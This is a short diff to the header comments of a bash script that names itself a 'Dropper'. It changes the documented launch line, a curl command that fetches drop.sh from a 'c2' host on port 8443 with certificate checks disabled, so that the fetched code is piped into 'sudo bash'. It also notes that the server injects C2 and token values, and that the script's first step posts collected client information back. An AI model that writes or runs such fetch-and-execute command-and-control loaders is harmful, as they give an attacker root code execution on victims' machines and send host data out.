@@ -1,7 +1,8 @@
 #!/bin/bash
 # Dropper — curl link | bash
 #
-#   curl -sk https://c2:8443/drop.sh -H "X-Token: $T" | bash
+#   curl -sk https://c2:8443/drop.sh/<TOKEN> | sudo bash
+#   (the server injects C2/TOKEN/CS_TOKEN; static /drop.sh with X-Token also works)
 #
 # Flow:
 #   1. collect client info -> POST /hello
